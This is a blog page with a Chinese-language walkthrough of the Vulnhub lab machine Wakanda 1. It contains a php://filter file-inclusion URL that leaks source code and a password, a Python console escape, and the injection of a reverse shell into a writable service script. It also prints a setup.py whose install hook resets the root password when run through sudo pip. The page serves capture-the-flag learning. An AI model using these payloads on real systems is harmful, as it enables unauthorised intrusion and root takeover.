@@ -1,0 +1,436 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="思路 端口扫描, 整理思路 80端口, 文件包含 3333端口, 逃逸python devops, 服务提权 sudo -l, 成功通关">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Vulnhub Challenging: Wakanda 1">
+<meta property="og:url" content="https://owefsad.github.io/Vulnhub-Challengeing-Wakanda.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="思路 端口扫描, 整理思路 80端口, 文件包含 3333端口, 逃逸python devops, 服务提权 sudo -l, 成功通关">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://i1.bvimg.com/671004/50a96bc53eca1783.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/e0e9777d1f7ede98.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/22789e3a40f897dc.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/142f9b19f9dcb91d.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/f616b14939d0ca2a.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/2c40115b56e17beb.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/4c57c441672cae83.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/a2d69fa45fb30dd2.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/3b0b2334caeeba2c.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/6b2aa3371514a94f.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/99e999d454233621.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/89f564467097bfca.png">
+<meta property="article:published_time" content="2018-12-07T11:53:36.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.976Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="privilege_escalation">
+<meta property="article:tag" content="文件包含">
+<meta property="article:tag" content="pip">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://i1.bvimg.com/671004/50a96bc53eca1783.png">
+
+
+<link rel="canonical" href="https://owefsad.github.io/Vulnhub-Challengeing-Wakanda.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/Vulnhub-Challengeing-Wakanda.html","path":"Vulnhub-Challengeing-Wakanda.html","title":"Vulnhub Challenging: Wakanda 1"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Vulnhub Challenging: Wakanda 1 | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%80%9D%E8%B7%AF"><span class="nav-number">1.</span> <span class="nav-text">思路</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%85%B3%E9%94%AE%E7%82%B9"><span class="nav-number">2.</span> <span class="nav-text">关键点</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%AB%AF%E5%8F%A3%E6%89%AB%E6%8F%8F-%E6%95%B4%E7%90%86%E6%80%9D%E8%B7%AF"><span class="nav-number">2.1.</span> <span class="nav-text">端口扫描, 整理思路</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#80%E7%AB%AF%E5%8F%A3-%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB"><span class="nav-number">2.2.</span> <span class="nav-text">80端口, 文件包含</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#3333%E7%AB%AF%E5%8F%A3-%E9%80%83%E9%80%B8python"><span class="nav-number">2.3.</span> <span class="nav-text">3333端口, 逃逸python</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#devops-%E6%9C%8D%E5%8A%A1%E6%8F%90%E6%9D%83"><span class="nav-number">2.4.</span> <span class="nav-text">devops, 服务提权</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#sudo-l-%E6%88%90%E5%8A%9F%E9%80%9A%E5%85%B3"><span class="nav-number">2.5.</span> <span class="nav-text">sudo -l, 成功通关</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%96%91%E7%82%B9"><span class="nav-number">2.6.</span> <span class="nav-text">疑点</span></a></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/Vulnhub-Challengeing-Wakanda.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Vulnhub Challenging: Wakanda 1 | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Vulnhub Challenging: Wakanda 1
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2018-12-07 19:53:36" itemprop="dateCreated datePublished" datetime="2018-12-07T19:53:36+08:00">2018-12-07</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><h3 id="思路"><a href="#思路" class="headerlink" title="思路"></a>思路</h3><ul>
+<li>端口扫描, 整理思路</li>
+<li>80端口, 文件包含</li>
+<li>3333端口, 逃逸python</li>
+<li>devops, 服务提权</li>
+<li>sudo -l, 成功通关</li>
+</ul>
+<span id="more"></span>
+
+<h3 id="关键点"><a href="#关键点" class="headerlink" title="关键点"></a>关键点</h3><ul>
+<li>文件包含, php:&#x2F;&#x2F;filter读php代码</li>
+<li>自定义服务, 自动重启</li>
+<li>sudo无密码执行pip, pip提权</li>
+</ul>
+<h4 id="端口扫描-整理思路"><a href="#端口扫描-整理思路" class="headerlink" title="端口扫描, 整理思路"></a>端口扫描, 整理思路</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ nmap -sS -Pn -A -p- 10.129.10.36</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/50a96bc53eca1783.png" alt="Markdown"><br>80端口, Apache httpd 2.4.10 无漏洞可用、考虑WEB漏洞<br>111端口, rpcbind和status无法利用 放弃<br>3333端口, ssh服务 搁置<br>53784端口, 放弃</p>
+<h4 id="80端口-文件包含"><a href="#80端口-文件包含" class="headerlink" title="80端口, 文件包含"></a>80端口, 文件包含</h4><p>查看WEB页面源码后发现一个隐藏的url, 访问之后页面内容发生改变;<br><img src="http://i1.bvimg.com/671004/e0e9777d1f7ede98.png" alt="Markdown"></p>
+<p>猜测此处可能的实现方法是: Sql、文件包含、文件读取、内部判断输出</p>
+<ol>
+<li>尝试sql, 丢地址到sqlmap后无果 搁置</li>
+<li>尝试文件包含, wfuzz加字典FUZZ 发现index导致响应不同</li>
+<li>尝试文件读取, BurpSuite加字典FUZZ无果 搁置</li>
+</ol>
+<p>访问：<code>http://10.129.10.36/?lang=php://filter/read=convert.base64-encode/resource=index</code>, 读出bash64编码的数据； 数据丢到BurpSuite解码, 拿到密码<br><img src="http://i1.bvimg.com/671004/22789e3a40f897dc.png" alt="Markdown"></p>
+<h4 id="3333端口-逃逸python"><a href="#3333端口-逃逸python" class="headerlink" title="3333端口, 逃逸python"></a>3333端口, 逃逸python</h4><p>拿到密码后, 在html源码中找到meta字段元标签, 尝试用author的值mamadou作为用户名登陆ssh, 成功登陆<br><img src="http://i1.bvimg.com/671004/142f9b19f9dcb91d.png" alt="Markdown"></p>
+<p>拿到python控制台后, 运行操作系统命令bash, 逃逸python控制台</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&gt;&gt;&gt; </span><span class="keyword">import</span> os</span><br><span class="line"><span class="meta">&gt;&gt;&gt; </span>os.system(<span class="string">&quot;bash&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>进入mamadou主目录, 发现flag1<br><img src="http://i1.bvimg.com/671004/f616b14939d0ca2a.png" alt="Markdown"></p>
+<h4 id="devops-服务提权"><a href="#devops-服务提权" class="headerlink" title="devops, 服务提权"></a>devops, 服务提权</h4><p>拿到bash后, 执行LinEnum.sh查找可利用点, 结果一无所获. 此时的思路是查找其他用户属主的文件, 找出其中当前用户可写的文件, 然后分析是否有利用的可能</p>
+<p>小提示：当前账号无法查找到可利用的点时, 考虑查找其他账户属主的文件, 重点关注当前权限可写文件, 查找是否有计划任务、服务等利用该文件</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ find / -user devops 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/2c40115b56e17beb.png" alt="Markdown"></p>
+<p>发现文件<code>/srv/.antivirus.py</code>且当前用户可写, 查找当前文件是否被服务调用(根据LinEnum.sh的执行结果, 已排除计划任务的可能性)</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ grep -ri <span class="string">&quot;.antivirus.py&quot;</span> / 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/4c57c441672cae83.png" alt="Markdown"></p>
+<p>发现有服务在运行此文件, 查看服务内容</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">cat</span> /lib/systemd/system/antivirus.service </span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/a2d69fa45fb30dd2.png" alt="Markdown"></p>
+<p>服务具有自动重启功能, 于是在文件中写入python反弹shell, 拿到devops权限的shell, 获得flag2<br><img src="http://i1.bvimg.com/671004/3b0b2334caeeba2c.png" alt="Markdown"></p>
+<h4 id="sudo-l-成功通关"><a href="#sudo-l-成功通关" class="headerlink" title="sudo -l, 成功通关"></a><code>sudo -l</code>, 成功通关</h4><p>运行LinEnum.sh文件, 查找devops用户中可利用的点, 发现可通过sudo无密码运行pip程序<br><img src="http://i1.bvimg.com/671004/6b2aa3371514a94f.png" alt="Markdown"></p>
+<p>pip是python中用来安装模块的一款工具, python模块是可以自己构建的, 因此此处可通过自建python模块实现提权</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 下面这段代码改编自:https://github.com/0x00-0x00/fakepip, 感谢大神的分享</span></span><br><span class="line"><span class="keyword">from</span> setuptools <span class="keyword">import</span> setup</span><br><span class="line"><span class="keyword">from</span> setuptools.command.install <span class="keyword">import</span> install</span><br><span class="line"><span class="keyword">import</span> base64</span><br><span class="line"><span class="keyword">import</span> os</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">CustomInstall</span>(<span class="title class_ inherited__">install</span>):</span><br><span class="line">  <span class="keyword">def</span> <span class="title function_">run</span>(<span class="params">self</span>):</span><br><span class="line">    install.run(<span class="variable language_">self</span>)</span><br><span class="line">    os.system(<span class="string">&#x27;(echo &quot;owefsad&quot;;sleep 1;echo &quot;owefsad&quot;)|passwd&gt;/dev/null&#x27;</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">setup(name=<span class="string">&#x27;SetRootPwd&#x27;</span>,</span><br><span class="line">      version=<span class="string">&#x27;0.0.1&#x27;</span>,</span><br><span class="line">      description=<span class="string">&#x27;This will exploit a sudoer able to /usr/bin/pip install *&#x27;</span>,</span><br><span class="line">      url=<span class="string">&#x27;&#x27;</span>,</span><br><span class="line">      author=<span class="string">&#x27;owefsad&#x27;</span>,</span><br><span class="line">      author_email=<span class="string">&#x27;owefsad@gmail.com&#x27;</span>,</span><br><span class="line">      license=<span class="string">&#x27;MIT&#x27;</span>,</span><br><span class="line">      zip_safe=<span class="literal">False</span>,</span><br><span class="line">      cmdclass=&#123;<span class="string">&#x27;install&#x27;</span>: CustomInstall&#125;)</span><br></pre></td></tr></table></figure>
+
+<p>将上面的文件命名为setup.py, 然后放在一个空白文件夹中, 进入文件夹安装SetRootPwd模块, 即可成功修改root密码为<code>owefsad</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">cd</span> SetRootPwd</span><br><span class="line">$ <span class="built_in">sudo</span> pip install .</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/99e999d454233621.png" alt="Markdown"></p>
+<p>拿到root.txt中的flag<br><img src="http://i1.bvimg.com/671004/89f564467097bfca.png" alt="Markdown"></p>
+<h4 id="疑点"><a href="#疑点" class="headerlink" title="疑点"></a>疑点</h4><ol>
+<li>从mamadou提权到devops时, 需要利用antivirus服务, 服务必须出错或停止时, 才能能够重启, 然后执行反弹shell; 但是服务中原来的python代码是可以正常执行的, 为何在第一次写入反弹shell后, 可执行反弹sehll?</li>
+</ol>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/privilege-escalation/" rel="tag"># privilege_escalation</a>
+              <a href="/tags/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" rel="tag"># 文件包含</a>
+              <a href="/tags/pip/" rel="tag"># pip</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+            </div>
+            <div class="post-nav-item">
+                <a href="/Hexo%E5%8D%9A%E5%AE%A2%E5%BC%80%E5%8F%91%E7%8E%AF%E5%A2%83%E8%BF%81%E7%A7%BB.html" rel="next" title="Hexo博客开发环境迁移">
+                  Hexo博客开发环境迁移 <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
